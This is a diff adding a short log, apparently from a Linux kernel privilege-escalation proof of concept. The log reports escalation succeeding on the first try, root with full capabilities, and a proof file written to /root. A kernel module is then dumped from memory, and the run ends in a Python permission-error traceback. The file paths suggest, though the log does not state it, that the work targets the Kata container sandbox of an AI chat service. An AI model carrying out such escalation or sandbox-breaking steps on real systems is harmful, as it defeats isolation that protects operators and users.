@@ -1,0 +1,19 @@
+up=606s
+[*] BASE=0xffffffff81000000
+[+] 第 1 次提权成功
+[+] back in userspace: uid=0 euid=0
+[+] /root/lpe_proof written, uid=0 in init userns
+uid=0(root) gid=0(root) groups=0(root)
+Uid:	0	0	0	0
+CapEff:	000001ffffffffff
+CapBnd:	000001ffffffffff
+NoNewPrivs:	0
+[*] CMD: /home/user/Doubao/chats/38460098737462530/kata-kernel-dump/poc/moddump.sh hpvs_030507 /home/user/Doubao/chats/38460098737462530/kata-kernel-dump/poc/logs/hpvs030507_mod.bin
+模块=hpvs_030507 src=0xffffffffc023e000 size=462848 dst=0x30000000
+Traceback (most recent call last):
+  File "/home/user/Doubao/chats/38460098737462530/kata-kernel-dump/poc/mkdump.py", line 22, in <module>
+    build(src, b"", out, "6.6.95.bck.4-rc6-amd64 SMP mod_unload modversions ",
+  File "/home/user/Doubao/chats/38460098737462530/kata-kernel-dump/poc/mkko2.py", line 67, in build
+    open(out, "wb").write(bytes(blob))
+    ^^^^^^^^^^^^^^^
+PermissionError: [Errno 13] Permission denied: '/tmp/d.ko'
